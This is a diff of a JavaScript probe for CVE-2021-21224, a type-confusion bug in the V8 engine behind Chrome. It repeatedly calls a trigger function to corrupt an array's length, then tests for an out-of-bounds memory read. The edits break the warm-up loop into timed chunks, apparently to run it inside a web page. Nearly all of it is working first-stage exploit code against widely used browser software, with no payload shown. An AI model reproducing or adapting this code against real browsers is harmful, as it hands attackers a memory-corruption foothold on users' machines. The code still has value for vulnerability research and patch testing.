@@ -1,6 +1,7 @@
-// CVE-2021-21224 trigger probe. Arch-independent first stage only.
+
 var print = (typeof print === 'function') ? print : console.log;
 if (typeof console === 'undefined') { var console = { log: function(){} }; }
+window.onerror = function (m) { print('p21224 ERR ' + m); return false; };
 var buf = new ArrayBuffer(8);
 var f64_buf = new Float64Array(buf);
 var u64_buf = new Uint32Array(buf);
@@ -47,19 +48,22 @@ function trigger(array) {
   return [corrupting_array, corrupted_array];
 }
 
-for (let i = 0; i < 30000; ++i) {
-  trigger(giant_array);
-}
+
 
 corrupted_array = trigger(giant_array)[1];
 
 var search_space = [[(0x8040000-8)/8, 0x805b000/8], [(0x805b000)/8, (0x83c1000/8)-1], [0x8400000/8, (0x8701000/8)-1], [0x8740000/8, (0x8ac1000/8)-1], [0x8b00000/8, (0x9101000/8)-1]];
 
-var t0 = Date.now();
-try { for (let i = 0; i < 30000; ++i) { trigger(giant_array); } } catch (e) { print('p21224 loop-threw ' + e.name); }
-var pair = trigger(giant_array);
-var len = pair[0].length;
-var oob = "no";
-try { var v = pair[0][0x100000 / 8 + 9]; if (typeof v === 'number') oob = "yes"; } catch (e) { oob = "throw:" + e.name; }
-print('p21224 giant=' + giant_array.length + ' corrupt_len=' + len + ' oob=' + oob + ' ms=' + (Date.now() - t0));
-print('p21224 RESULT ' + (len !== 2 ? 'LEN-CORRUPT' : 'no-corrupt'));
+var total = 0;
+function chunk() {
+  var end = total + 3000;
+  try { for (; total < end && total < 30000; ++total) trigger(giant_array); } catch (e) { print('p21224 loop-threw ' + e.name); }
+  if (total < 30000) { if (total % 9000 === 0) print('p21224 progress ' + total); setTimeout(chunk, 0); return; }
+  var pair; try { pair = trigger(giant_array); } catch (e) { print('p21224 final-threw ' + e.name); return; }
+  var len = pair[0].length, oob = "no";
+  try { var v = pair[0][0x100000 / 8 + 9]; if (typeof v === 'number') oob = "yes"; } catch (e) { oob = "throw:" + e.name; }
+  print('p21224 giant=' + giant_array.length + ' corrupt_len=' + len + ' oob=' + oob);
+  print('p21224 RESULT ' + (len !== 2 ? 'LEN-CORRUPT' : 'no-corrupt'));
+}
+print('p21224 loaded, starting async');
+setTimeout(chunk, 1200);
